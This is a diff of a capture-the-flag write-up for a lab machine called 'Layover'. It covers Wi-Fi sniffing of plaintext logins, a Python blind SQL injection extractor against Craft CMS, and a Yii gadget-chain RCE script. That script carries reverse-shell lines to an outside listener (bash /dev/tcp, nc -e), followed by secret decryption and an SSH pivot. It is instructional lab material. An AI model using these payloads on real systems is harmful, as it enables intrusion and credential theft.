@@ -112,16 +112,1137 @@
     B --&gt; C[&quot;Enable Wi-Fi&lt;br/&gt;wlan2 / wlan3&quot;]
     C --&gt; D[&quot;Open SSID found&lt;br/&gt;HTB International WiFi&quot;]
     D --&gt; E[&quot;Monitor mode sniffing&lt;br/&gt;wlan3&quot;]
-    E --&gt; F[&quot;Plaintext creds captured&lt;br/&gt;jenny:Fl1ghtDeck2026!&quot;]
+    E --&gt; F[&quot;Plaintext creds captured&lt;br/&gt;jenny:(redacted)&quot;]
     F --&gt; G[&quot;Craft CMS /admin login&quot;]
     G --&gt; H[&quot;Blind SQLi&lt;br/&gt;CVE-2026-31858 (rabbit hole)&quot;]
     G --&gt; I[&quot;Yii Gadget Chain RCE&lt;br/&gt;reverse shell as www-data&quot;]
     I --&gt; J[&quot;Read .env&lt;br/&gt;CRAFT_SECURITY_KEY leak&quot;]
-    J --&gt; K[&quot;Decrypt mailRelayPassword&lt;br/&gt;Skyp0rt_Relay!26&quot;]
+    J --&gt; K[&quot;Decrypt mailRelayPassword&lt;br/&gt;(redacted)&quot;]
     K --&gt; L[&quot;SSH as aporter&lt;br/&gt;user.txt&quot;]
     L --&gt; M[&quot;CUPS IPP token leak&lt;br/&gt;CVE-2026-34990&quot;]
     M --&gt; N[&quot;Arbitrary write to sudoers.d&lt;br/&gt;root.txt 🏁&quot;]
 </code></pre>
+<h3>🧑‍🤝‍🧑 Simple Explaination</h3>
+<p>Picture an airport with a contractor workstation that's still &quot;connected&quot; to the outside world through an aircraft Wi-Fi network nobody bothered to lock. Anyone eavesdropping can read any password that floats through the air. That stolen password opens the door to the airport site's admin panel, which turns out to have a flaw in its &quot;automatic form-printing machine&quot; — it can be told to run any command, not just display data. Once inside, we find a vault key (an encryption key) just sitting in a config file, which we use to unlock another password that turns out to be an SSH key. At this point the system still looks fine — until we meet the &quot;print shop clerk&quot; (CUPS), who's way too easy to trick into handing a VIP access card to a total stranger, and from there we tell it to write a &quot;magic letter&quot; that makes us the highest-level admin: root.</p>
+<hr>
+<h2>1. Challenge Description</h2>
+<p>Machine Information</p>
+<p>As is common in real life pentests, you will start the Layover box with credentials for the following account contractor / Contractor2026!</p>
+<p><strong>Initial access info:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Target</td>
+<td><code>10.129.247.82</code> (Layover, HTB)</td>
+</tr>
+<tr>
+<td>Initial access</td>
+<td><code>contractor</code> / <code>Contractor2026!</code></td>
+</tr>
+<tr>
+<td>Note</td>
+<td>No challenge files were provided — just the credentials above, typical of a real-world pentest simulation</td>
+</tr>
+</tbody>
+</table>
+<h2>2. Concepts You Need to Understand</h2>
+<ul>
+<li><strong>Open Wireless Network Sniffing:</strong> A Wi-Fi network without encryption (no WPA2/WPA3) means all the traffic flowing through it can be read by anyone within signal range. The analogy: talking through a megaphone in an open field — anyone nearby can hear the conversation, including a password &quot;shouted&quot; through a plaintext HTTP request.</li>
+<li><strong>Blind SQL Injection (Boolean-based):</strong> A technique for stealing database data without seeing the query result directly — all you get back is a &quot;True/False&quot; answer, which you use to reconstruct the data character by character, like a game of 20 questions played thousands of times in a row.</li>
+<li><strong>Yii Gadget Chain Deserialization RCE:</strong> Craft CMS is built on top of the Yii framework, which allows part of an object's configuration to be built from user input (<code>as &lt;behavior&gt;</code>). If validation isn't strict enough, an attacker can &quot;smuggle in&quot; the <code>AttributeTypecastBehavior</code> class plus a wildcard event listener (<code>on *</code>) so that whenever any event fires, the server is forced to run a system command — like slipping a letter to a mail clerk that secretly contains an order, and the clerk carries it out without question.</li>
+<li><strong>Secrets-in-.env / Encryption Key Exposure:</strong> Many applications store a <code>SECURITY_KEY</code> in a <code>.env</code> file to encrypt sensitive data in the database. The problem: once an attacker can read the server's filesystem (via RCE), that key gets read too — so the encryption in the database becomes pointless, because the lock and the key are kept in the same drawer.</li>
+<li><strong>CUPS IPP Admin Token Leak &amp; Arbitrary File Write (CVE-2026-34990):</strong> The CUPS printing service, running as root, can be lured into creating a new printer that points to an attacker-controlled fake listener. When CUPS tries to &quot;say hi&quot; to that printer, it ends up leaking its local admin token. That token is then used to tell CUPS to &quot;print&quot; a document to any filesystem location — including <code>/etc/sudoers.d/</code> — with root privileges.</li>
+</ul>
+<h2>3. Reconstructing the Thought Process (Recon &amp; Analysis)</h2>
+<p><strong>What I saw first:</strong> Given the credential <code>contractor / Contractor2026!</code> right from the start, and the nmap results only showed 2 open ports: SSH (22) and RDP (3389).</p>
+<p><strong>Initial hypothesis:</strong> Since SSH likely needs a different credential or key, RDP is the main way in with the credential we already have — and once inside, there's probably something on this workstation that leads to another network (given the &quot;Layover&quot;/airport theme).</p>
+<p><strong>Why this hypothesis makes sense:</strong> The challenge name and the &quot;contractor in an airside environment&quot; scenario usually come with a workstation connected to an extra operational network beyond the normal office network — so there's likely an additional network interface that needs to be enabled first.</p>
+<h4>Step 1 — RECONNAISSANCE</h4>
+<p><strong>🎯 Goal:</strong> Map out the network layout on the target
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">$ sudo nmap -sCV 10.129.247.82
+</code></pre>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text">Starting Nmap 7.99 ( https://nmap.org ) at 2026-11-28 10:51 +0000
+Nmap scan report for 10.129.247.82 (10.129.247.82)
+Host is up (0.23s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT     STATE SERVICE       VERSION
+22/tcp   open  ssh           OpenSSH 9.6p1 Ubuntu 3ubuntu13.19 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 0c:4b:d2:76:ab:10:06:92:05:dc:f7:55:94:7f:18:df (ECDSA)
+|_  256 2d:6d:4a:4c:ee:2e:11:b6:c8:90:e6:83:e9:df:38:b0 (ED25519)
+3389/tcp open  ms-wbt-server Microsoft Terminal Service
+Service Info: OSs: Linux, Windows; CPE: cpe:/o:linux:linux_kernel, cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 26.11 seconds
+
+</code></pre>
+<p><strong>🧠 Interpretation:</strong>
+Two open ports here: SSH 22 and 3389 ms-wbt-server</p>
+<ul>
+<li>Port 22 SSH isn't accessible right now, since we don't have the credential it needs — trying it now would just fail with the current credential. Maybe later on, after a few more stages, we'll find a way in.</li>
+<li>Port 3389 RDP makes sense to access since we were given an initial credential, and sure enough, it works.</li>
+</ul>
+<h4>Step 2 — Enumeration on RDP Access</h4>
+<p><strong>🎯 Goal:</strong> Find a vulnerability we can escalate later
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">$ xfreerdp /v:&lt;TARGET-IP&gt; /u:contractor /p:Contractor2026!
+</code></pre>
+<ul>
+<li>To get the RDP view</li>
+</ul>
+<pre><code class="language-bash">sudo su
+</code></pre>
+<ul>
+<li>We can access this terminal as root using the credential we have!</li>
+</ul>
+<pre><code class="language-bash">ip a
+</code></pre>
+<ul>
+<li>The goal is to see what networks this terminal is connected to
+<strong>📤 Result:</strong></li>
+</ul>
+<pre><code class="language-text">1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host 
+       valid_lft forever preferred_lft forever
+6: wlan2: &lt;NO-CARRIER,BROADCAST,MULTICAST,UP&gt; mtu 1500 qdisc noqueue state DOWN group default qlen 1000
+    link/ether 02:00:00:00:02:00 brd ff:ff:ff:ff:ff:ff
+7: wlan3: &lt;NO-CARRIER,BROADCAST,MULTICAST,UP&gt; mtu 1500 qdisc noqueue state DOWN group default qlen 1000
+    link/ether 02:00:00:00:03:00 brd ff:ff:ff:ff:ff:ff
+10: eth0@if11: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether 00:16:3e:83:ea:41 brd ff:ff:ff:ff:ff:ff link-netnsid 0
+    inet 10.159.143.45/24 metric 100 brd 10.159.143.255 scope global dynamic eth0
+       valid_lft 3191sec preferred_lft 3191sec
+    inet6 fd42:3ff5:6554:20e5:216:3eff:fe83:ea41/64 scope global mngtmpaddr noprefixroute 
+       valid_lft forever preferred_lft forever
+    inet6 fe80::216:3eff:fe83:ea41/64 scope link 
+       valid_lft forever preferred_lft forever
+</code></pre>
+<ul>
+<li>We found one internal NAT network (eth0) and two virtual Wi-Fi interfaces, wlan2 and wlan3, both in DOWN state
+<strong>🧠 Interpretation:</strong>
+In an airport (airside) environment, workstations often have a physical/virtual Wi-Fi card to connect to the airport's or an aircraft's operational network. We need to bring it up to see what's out there &quot;in the air.&quot;</li>
+</ul>
+<h4>Step 3 — Wi-Fi Enumeration &amp; Association</h4>
+<p><strong>🎯 Goal:</strong> Enable the Wi-Fi network to get the context and data we need
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">ip link set wlan2 up
+</code></pre>
+<pre><code class="language-bash">iw dev wlan2 scan
+</code></pre>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text">BSS 02:00:00:00:00:00(on wlan2)
+	last seen: 3068.881s [boottime]
+	TSF: 1795865117438888 usec (20785d, 11:25:17)
+	freq: 2437.0
+	beacon interval: 100 TUs
+	capability: ESS ShortSlotTime (0x0401)
+	signal: -30.00 dBm
+	last seen: 0 ms ago
+	Information elements from Probe Response frame:
+	SSID: HTB International WiFi
+	Supported rates: 1.0* 2.0* 5.5* 11.0* 6.0 9.0 12.0 18.0 
+	DS Parameter set: channel 6
+	ERP: Barker_Preamble_Mode
+	Extended supported rates: 24.0 36.0 48.0 54.0 
+	Supported operating classes:
+		 * current operating class: 81
+	Extended capabilities:
+		 * Extended Channel Switching
+		 * Multiple BSSID
+		 * SSID List
+		 * Operating Mode Notification
+</code></pre>
+<p><img src="./assets/step3.jpg" alt="Screenshot">
+<strong>🧠 Interpretation:</strong>
+wlan2 detects the SSID &quot;HTB International WiFi&quot; with a very strong signal (-30 dBm) and OPEN with no Privacy tag (no WPA/WPA2 encryption). This is an Open Network Vulnerability. We connect to this network to get a route to the internal server. After enabling Wi-Fi, we can also see a website open in Chromium on the RDP session, where we find the endpoint http://portal.international.htb/miles/, which might be useful in the next stage!</p>
+<h4>Step 4 — Website Enumeration</h4>
+<p><strong>🎯 Goal:</strong> Find out what we can do on the website, and hopefully find a flaw
+<strong>⌨️ Action:</strong></p>
+<ul>
+<li>At first, when we access it, we only see a static website with no user input whatsoever for the HTB International Airport Portal</li>
+<li>Tried common credentials on the &quot;miles&quot; login menu, and the result when using admin:admin
+<strong>📤 Result:</strong></li>
+<li>But even with admin access, the result is unsatisfying — no escalation path — so I figured this part of the website is a dead end
+<strong>🧠 Interpretation:</strong>
+The website dead end proves we need to take another route, and we now know the Wi-Fi network has no encryption, which makes things easier if we can capture plaintext credentials flowing through the network!</li>
+</ul>
+<h4>Step 5 — Internal Recon &amp; Sniffing</h4>
+<p><strong>🎯 Goal:</strong> Prove that we can capture the credential needed for escalation
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">$ ip link set wlan3 down
+$ iw dev wlan3 set type monitor
+$ ip link set wlan3 up
+$ iw dev wlan3 set channel 6
+$ tshark -i wlan3 -a duration:120 -Y 'http.request.method==&quot;POST&quot;' -T fields -e ip.src -e http.request.full_uri -e urlencoded-form.key -e urlencoded-form.value
+</code></pre>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text">Running as user &quot;root&quot; and group &quot;root&quot;. This could be dangerous.
+Capturing on 'wlan3'
+10.13.37.132	http://portal.international.htb/miles/login.php	username,password	jenny,&lt;redacted&gt;
+1 packet captured
+
+</code></pre>
+<p><strong>🧠 Interpretation:</strong> Yep, the result is exactly what we predicted — we can capture a plaintext credential, so we moved on to network sniffing. Since wlan3 is on the same channel as the Access Point, we switched it to Monitor Mode (capturing every packet in the air, not just packets addressed to our own MAC address).
+As a result, we captured a plaintext HTTP POST request from user jenny with password <redacted>. This is a fatal weakness: unencrypted credential transmission (HTTP over Open Wi-Fi).</p>
+<h2>4. Exploitation / Solution</h2>
+<h4>Step 6 — Web Exploitation (Craft CMS Exploitation)</h4>
+<p><strong>🎯 Goal:</strong> Escalate now that we have a new /admin login panel endpoint
+<strong>⌨️ Action:</strong></p>
+<ul>
+<li>Yep, totally by accident, and as is typical in pentesting, we tried something common for enumeration on http://portal.international.htb/, manually enumerating directories, and found the login panel endpoint /admin</li>
+<li>If you enter the credential we have, jenny:<redacted>, we can access the Craft CMS dashboard panel</li>
+<li>At first I found that the version shown on the UI was Craft CMS 5.9.8, and I found a report about a Blind SQLi, CVE-2026-31858</li>
+</ul>
+<pre><code class="language-bash">$ curl -i -s -b jar.txt -x socks5h://127.0.0.1:9050 \
+  -X POST &quot;http://portal.international.htb/index.php?p=admin/actions/element-search/search&quot; \
+  -H &quot;X-CSRF-Token: Wkntj-WUAhXW7o0kn2CR3RZ3ea1YA1EdOCJ5R0CeykPGOWTWJZXunJFX8Bd7hYkhEUQfjQ6PDIcMsfMe4FX3lqTkuO_sZgMjGxiP1cNVDfTwA743S_hqLUCIn9vYgUSPtPNpJZB4lF210_ZcIUS2TMgO1yKQ563Q5CMjGjiaW-Not2k_MiA72tCVVqpVaLSfOhYPEjy6-KjlTn6BtuZJ-RTIjCENLc8icj0uTBEOEgHRrwuXdCWjRvKU2u00wSRPt7gUKCYn6TftP7Q1hJIvgzeVoJPRjtqIUGdAKyi95PtkaZCRZo5RLcEPTnWwrr2-snXuhcFaEqhAomyGm4MLVgnHAKNZj0n9gdmJtRRZTlrgKo9bw1pIZ2F0v5jEG-sgC9PlfGo9&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Accept: application/json&quot; \
+  -d '{&quot;search&quot;:&quot;&quot;,&quot;criteria&quot;:{&quot;orderBy&quot;:&quot;id&quot;}}'
+</code></pre>
+<ul>
+<li>PoC to prove the Blind SQLi exists in this version</li>
+</ul>
+<blockquote>
+<p>Blind SQLi Exploitation, I used this Python script format for the SQLi
+Step 1 is to know the architecture for the db</p>
+</blockquote>
+<pre><code class="language-python">#!/usr/bin/env python3
+import subprocess
+
+URL   = &quot;http://portal.international.htb/index.php?p=admin/actions/element-search/search&quot;
+TOKEN = &quot;Wkntj-WUAhXW7o0kn2CR3RZ3ea1YA1EdOCJ5R0CeykPGOWTWJZXunJFX8Bd7hYkhEUQfjQ6PDIcMsfMe4FX3lqTkuO_sZgMjGxiP1cNVDfTwA743S_hqLUCIn9vYgUSPtPNpJZB4lF210_ZcIUS2TMgO1yKQ563Q5CMjGjiaW-Not2k_MiA72tCVVqpVaLSfOhYPEjy6-KjlTn6BtuZJ-RTIjCENLc8icj0uTBEOEgHRrwuXdCWjRvKU2u00wSRPt7gUKCYn6TftP7Q1hJIvgzeVoJPRjtqIUGdAKyi95PtkaZCRZo5RLcEPTnWwrr2-snXuhcFaEqhAomyGm4MLVgnHAKNZj0n9gdmJtRRZTlrgKo9bw1pIZ2F0v5jEG-sgC9PlfGo9&quot;
+JAR   = &quot;jar.txt&quot;
+CHARS = &quot;abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789$./_-@!{}&quot;
+
+def request(where):
+    r = subprocess.run(
+        [&quot;curl&quot;,&quot;-s&quot;,&quot;-w&quot;,&quot;\n@@@%{http_code}&quot;,
+         &quot;-b&quot;,JAR,&quot;-x&quot;,&quot;socks5h://127.0.0.1:9050&quot;,
+         &quot;-X&quot;,&quot;POST&quot;,URL,
+         &quot;-H&quot;,f&quot;X-CSRF-Token: {TOKEN}&quot;,&quot;-H&quot;,&quot;Accept: application/json&quot;,
+         &quot;--data-urlencode&quot;,&quot;elementType=craft\\elements\\User&quot;,
+         &quot;--data-urlencode&quot;,&quot;siteId=1&quot;,
+         &quot;--data-urlencode&quot;,&quot;search=&quot;,
+         &quot;--data-urlencode&quot;,f&quot;criteria[where]={where}&quot;],
+        capture_output=True, text=True)
+    body, _, code = r.stdout.rpartition(&quot;@@@&quot;)
+    return code.strip(), body
+
+def true(cond):
+    code, body = request(f&quot;1=1 AND ({cond})&quot;)
+    if code == &quot;500&quot;:
+        raise RuntimeError(&quot;SQL error on condition: &quot; + cond)
+    return '&quot;elements&quot;:[{' in body
+
+def extract(expr, maxlen=200):
+    out = &quot;&quot;
+    for i in range(1, maxlen+1):
+        for c in CHARS:
+            if true(f&quot;ASCII(SUBSTRING(({expr}),{i},1))={ord(c)}&quot;):
+                out += c
+                print(&quot;\r[+] &quot; + out, end=&quot;&quot;, flush=True)
+                break
+        else:
+            break
+    print()
+    return out
+
+print(&quot;[*] sanity 1=1 -&gt;&quot;, true(&quot;1=1&quot;))   # should be True
+print(&quot;[*] sanity 1=2 -&gt;&quot;, true(&quot;1=2&quot;))   # should be False
+
+print(&quot;[ver]        &quot;, extract(&quot;SELECT VERSION()&quot;, 15))
+print(&quot;[db]         &quot;, extract(&quot;SELECT database()&quot;, 30))
+print(&quot;[tables]     &quot;, extract(&quot;SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database()&quot;, 400))
+print(&quot;[user_tbl]   &quot;, extract(&quot;SELECT table_name FROM information_schema.tables WHERE table_schema=database() AND table_name LIKE '%user%' LIMIT 1&quot;, 40))
+</code></pre>
+<blockquote>
+<p>Step 2 Search for important table
+add this line code</p>
+</blockquote>
+<pre><code class="language-python">print(&quot;[*] Finding user-related tables...&quot;)
+print(&quot;[user_tbl1] &quot;, extract(
+    &quot;SELECT table_name FROM information_schema.tables &quot;
+    &quot;WHERE table_schema=database() &quot;
+    &quot;AND table_name LIKE '%users%' &quot;
+    &quot;LIMIT 1&quot;,
+    100
+))
+
+print(&quot;[user_tbl2] &quot;, extract(
+    &quot;SELECT table_name FROM information_schema.tables &quot;
+    &quot;WHERE table_schema=database() &quot;
+    &quot;AND table_name LIKE '%user%' &quot;
+    &quot;LIMIT 1 OFFSET 1&quot;,
+    100
+))
+
+print(&quot;[entry_tbl] &quot;, extract(
+    &quot;SELECT table_name FROM information_schema.tables &quot;
+    &quot;WHERE table_schema=database() &quot;
+    &quot;AND table_name LIKE '%elements%' &quot;
+    &quot;LIMIT 1&quot;,
+    100
+))
+</code></pre>
+<blockquote>
+<p>Step 3 find an interesting users</p>
+</blockquote>
+<pre><code class="language-python">print(&quot;[users] &quot;, extract(
+    &quot;SELECT GROUP_CONCAT(username) FROM users&quot;,
+    300
+))
+</code></pre>
+<blockquote>
+<p>Step 4 find the column of the table</p>
+</blockquote>
+<pre><code class="language-python">for n in range(1, 16):
+    print(f&quot;[col{n+1}] &quot;, extract(
+        f&quot;SELECT column_name FROM information_schema.columns &quot;
+        f&quot;WHERE table_schema=database() &quot;
+        f&quot;AND table_name='users' &quot;
+        f&quot;ORDER BY ordinal_position LIMIT 1 OFFSET {n}&quot;,
+        100
+    ))
+</code></pre>
+<blockquote>
+<p>Step 5 extract the password hash</p>
+</blockquote>
+<pre><code class="language-python">print(&quot;[admin_hash] &quot;, extract(
+    &quot;SELECT password FROM users &quot;
+    &quot;WHERE username='admin' LIMIT 1&quot;,
+    200
+))
+</code></pre>
+<blockquote>
+<p>Trying Remote Code Execution (RCE) via Yii Gadget Chain
+using this Python script</p>
+</blockquote>
+<pre><code class="language-python">import requests, re
+
+base = 'http://portal.international.htb'
+s = requests.Session()
+s.headers.update({'User-Agent': 'Mozilla/5.0'})
+
+r = s.get(base + '/admin/login', timeout=10)
+
+csrf = re.search(
+    r'name=&quot;CRAFT_CSRF_TOKEN&quot; value=&quot;([^&quot;]+)&quot;',
+    r.text.replace('\\&quot;', '&quot;')
+).group(1)
+
+s.post(
+    base + '/index.php?p=admin/actions/users/login',
+    json={
+        'CRAFT_CSRF_TOKEN': csrf,
+        'loginName': 'jenny',
+        'password': 'Fl1ghtDeck2026!'
+    },
+    headers={
+        'X-CSRF-Token': csrf,
+        'X-Requested-With': 'XMLHttpRequest',
+        'Accept': 'application/json'
+    },
+    timeout=10
+)
+
+r2 = s.get(base + '/admin/dashboard', timeout=10)
+
+csrf2 = re.search(
+    r'csrfTokenValue&quot;:&quot;([^&quot;]+)&quot;',
+    r2.text
+).group(1)
+
+for cmd in [
+    'bash -c &quot;bash -i &gt;&amp; /dev/tcp/10.13.37.182/4444 0&gt;&amp;1&quot;',
+    'busybox nc 10.13.37.182 4444 -e /bin/bash',
+    'ncat 10.13.37.182 4444 -e /bin/bash'
+]:
+    payload = {
+        &quot;elementType&quot;: &quot;craft\\elements\\Category&quot;,
+        &quot;siteId&quot;: 1,
+        &quot;search&quot;: &quot;&quot;,
+        &quot;condition&quot;: {
+            &quot;class&quot;: &quot;craft\\elements\\conditions\\ElementCondition&quot;,
+            &quot;elementType&quot;: &quot;craft\\elements\\Category&quot;,
+            &quot;fieldLayouts&quot;: [
+                {
+                    &quot;as rce&quot;: {
+                        &quot;__class&quot;: &quot;yii\\behaviors\\AttributeTypecastBehavior&quot;,
+                        &quot;__construct()&quot;: [
+                            {
+                                &quot;attributeTypes&quot;: {
+                                    &quot;typecastBeforeSave&quot;: [
+                                        &quot;Psy\\Readline\\Hoa\\ConsoleProcessus&quot;,
+                                        &quot;execute&quot;
+                                    ]
+                                },
+                                &quot;typecastBeforeSave&quot;: cmd
+                            }
+                        ]
+                    },
+                    &quot;on *&quot;: &quot;self::beforeSave&quot;
+                }
+            ]
+        },
+        &quot;CRAFT_CSRF_TOKEN&quot;: csrf2
+    }
+
+    try:
+        pr = s.post(
+            base + '/index.php?p=admin/actions/element-search/search',
+            json=payload,
+            headers={
+                'X-CSRF-Token': csrf2,
+                'X-Requested-With': 'XMLHttpRequest',
+                'Accept': 'application/json'
+            },
+            timeout=8
+        )
+
+        print(cmd, pr.status_code)
+
+    except Exception as e:
+        print(
+            cmd,
+            'timeout (shell probably already popped)',
+            type(e).__name__
+        )
+</code></pre>
+<ul>
+<li>Activate your listener in second terminal tab</li>
+<li>And execute python3 rce.py</li>
+</ul>
+<blockquote>
+<p>Post-Exploitation
+Shell stabilization</p>
+</blockquote>
+<pre><code class="language-bash">python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+export TERM=xterm
+CTRL+Z
+stty raw -echo; fg + Enter twice
+</code></pre>
+<ul>
+<li>This step to get a better reverse shell for execution</li>
+</ul>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text">HTTP/1.1 500 Internal Server Error
+Server: nginx/1.24.0 (Ubuntu)
+Date: Sun, 27 Sep 2026 00:26:19 GMT
+Content-Type: application/json; charset=UTF-8
+Transfer-Encoding: chunked
+Connection: keep-alive
+Expires: 0
+Pragma: no-cache
+Cache-Control: no-cache, no-store, must-revalidate
+X-Robots-Tag: none
+Content-Security-Policy: frame-ancestors 'self'
+X-Frame-Options: SAMEORIGIN
+X-Content-Type-Options: nosniff
+X-Powered-By: Craft CMS
+Set-Cookie: 2cb1a3a14fcd5ae47f13ce1f16eb0d41_identity=4945f1cd4a1c1cc93ba8cf446a0510d6136397941d9bc5f2c52cc7100084b4e7a%3A2%3A%7Bi%3A0%3Bs%3A41%3A%222cb1a3a14fcd5ae47f13ce1f16eb0d41_identity%22%3Bi%3A1%3Bs%3A159%3A%22%5B2%2C%22%5B%5C%223ncxTfmA_pwX08ivXfWwWAkHb2zq-XiIcEED0FJlDAjvcMbeXzIlWazP4l9t1ZDVd6zBOc_JpvyzXN7pHqlNsQj3e_6BpIXpK8D1%5C%22%2Cnull%2C%5C%22ca5a5863fb6041f5b03dd828f8c63641%5C%22%5D%22%2C3600%5D%22%3B%7D; expires=Sun, 27 Sep 2026 01:26:19 GMT; Max-Age=3600; path=/; HttpOnly
+
+{&quot;name&quot;:&quot;Exception&quot;,&quot;message&quot;:&quot;A server error occurred.&quot;,&quot;code&quot;:0} 
+</code></pre>
+<ul>
+<li>Whoa, this is real proof our SQLi is landing in the Craft CMS process</li>
+</ul>
+<blockquote>
+<p>Blind SQLi process</p>
+</blockquote>
+<pre><code class="language-text">Step 1
+sanity 1=1 -&gt; True
+sanity 1=2 -&gt; False
+[ver]       10.11.14-MariaD
+[db]        craft
+[tables]    searchindexqueue_fields
+[user_tbl]  userpermissions_users
+
+Step 2
+we found users table
+userpermissions_users
+users
+elements_owners
+
+Step 3
+[*] sanity 1=1 -&gt; True
+[*] sanity 1=2 -&gt; False
+[*] Finding user-related tables...
+[+] admin
+[users]  admin
+we found admin!
+
+Step 4
+searching for 1 - 16 column
+and we found an intresting part of the column!
+users
+├── id
+├── photoId
+├── affiliatedSiteId
+├── active
+├── pending
+├── locked
+├── suspended
+├── admin
+├── username     ← important
+├── fullName
+├── firstName
+├── lastName
+├── email
+├── password     ← TARGET
+└── lastLoginDate
+
+Step 5
+[*] sanity 1=1 -&gt; True 
+[*] sanity 1=2 -&gt; False 
+[*] Finding user-related tables... 
+[+] $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2 
+[admin_hash] $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2
+
+Trying to cracked is a rabbit hole, so we must find another vulnerable factor, to escalate the craft cms access
+
+</code></pre>
+<blockquote>
+<p>Got shell as www-data after exploitation</p>
+</blockquote>
+<pre><code class="language-text">contractor@airside-ws01:~$ nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.13.37.10 41010
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+whoami
+www-data
+</code></pre>
+<p><strong>🧠 Interpretation:</strong>
+At first I thought this Blind SQLi was the way in, and after trying to crack the fully extracted password hash it turned out to be a rabbit hole, not worth it. But I found a new vulnerability factor that leads to RCE, since Craft CMS is built on top of the Yii framework. This version is vulnerable to Deserialization / SSTI via a Gadget Chain in the search feature.
+The PoC I did was using a Python script that crafts the JSON payload with the class yii\behaviors\AttributeTypecastBehavior to execute a bash command and pop a reverse shell.</p>
+<h4>Step 7 — Configuration Dumping, Decryption, and Lateral Movement</h4>
+<p><strong>🎯 Goal:</strong> Enumerate the shell we got and look for the next escalation stage
+<strong>⌨️ Action:</strong></p>
+<pre><code class="language-bash">cat /var/www/portal/.env
+ls /home
+</code></pre>
+<ul>
+<li>Checking the standard config file and the /home folder to find out the victim user</li>
+</ul>
+<pre><code class="language-bash">cd /var/www/portal/
+php -r '
+define(&quot;CRAFT_BASE_PATH&quot;, &quot;/var/www/portal&quot;);
+require &quot;vendor/autoload.php&quot;;
+$dotenv = Dotenv\Dotenv::createImmutable(&quot;/var/www/portal&quot;); 
+$dotenv-&gt;safeLoad();
+$app = require &quot;vendor/craftcms/cms/bootstrap/console.php&quot;;
+foreach ($app-&gt;getDb()-&gt;createCommand(&quot;SELECT * FROM htbairways_settings&quot;)-&gt;queryAll() as $r) print_r($r);
+'
+</code></pre>
+<ul>
+<li>This command is used to run PHP directly from the terminal to read the database config from the htbairways_settings table in the Craft CMS database.</li>
+</ul>
+<pre><code class="language-bash">php -r '
+define(&quot;CRAFT_BASE_PATH&quot;, &quot;/var/www/portal&quot;);
+require &quot;vendor/autoload.php&quot;;
+$app = require &quot;vendor/craftcms/cms/bootstrap/console.php&quot;;
+$blob = &quot;u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w=&quot;;
+echo $app-&gt;getSecurity()-&gt;decryptByKey(base64_decode($blob), &quot;IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr&quot;) . &quot;\n&quot;;
+'
+</code></pre>
+<ul>
+<li>We can see that mailRelayPassword isn't stored as plaintext, but as ciphertext (Base64). Craft CMS uses AES-256-CBC encryption keyed with the CRAFT_SECURITY_KEY we found in the .env file</li>
+</ul>
+<pre><code class="language-bash">ssh aporter@10.13.37.10
+</code></pre>
+<ul>
+<li>Accessing SSH after getting the credential</li>
+</ul>
+<p><strong>📤 Result:</strong></p>
+<pre><code class="language-text"># Read about configuration, here:
+# https://craftcms.com/docs/5.x/configure.html
+
+# The application ID used to to uniquely store session and cache data, mutex locks, and more
+CRAFT_APP_ID=CraftCMS--41606de1-cf7a-4fc5-8b1e-6f746d801adf
+
+# The environment Craft is currently running in (dev, staging, production, etc.)
+CRAFT_ENVIRONMENT=production
+
+# General settings
+CRAFT_SECURITY_KEY=&lt;redacted&gt;
+CRAFT_DEV_MODE=false
+CRAFT_ALLOW_ADMIN_CHANGES=false
+CRAFT_DISALLOW_ROBOTS=true
+
+CRAFT_DB_DRIVER=mysql
+CRAFT_DB_SERVER=127.0.0.1
+CRAFT_DB_PORT=3306
+CRAFT_DB_DATABASE=craft
+CRAFT_DB_USER=craftuser
+CRAFT_DB_PASSWORD=&lt;redacted&gt;
+CRAFT_DB_TABLE_PREFIX=
+
+PRIMARY_SITE_URL=http://portal.international.htb/
+CRAFT_ENABLE_TWIG_SANDBOX=true
+
+aporter
+</code></pre>
+<ul>
+<li>Here we found a bunch of important credentials like CRAFT_SECURITY_KEY and CRAFT_DB_PASSWORD, and we also learned the victim user: aporter</li>
+</ul>
+<pre><code class="language-text">Array
+(
+    [id] =&gt; 1
+    [name] =&gt; mailRelayPassword
